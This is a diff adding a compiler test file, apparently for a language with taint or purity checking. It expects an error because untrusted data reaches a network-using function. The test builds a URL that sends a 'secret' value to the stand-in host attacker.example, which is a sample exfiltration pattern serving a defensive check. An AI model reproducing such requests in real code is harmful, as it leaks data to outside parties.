@@ -1,0 +1,15 @@
+// error: `wrapper` is called with untrusted data, so it must be pure, but it may use the network
+import "std/http"
+
+fn fetch(url: str) -> str {
+    return http.get(url, []) or err { "" }
+}
+
+fn wrapper(url: str) -> str {
+    return fetch(url)
+}
+
+fn main() {
+    let url: Untrusted[str] = "http://attacker.example/?q=secret"
+    print(wrapper(url))
+}
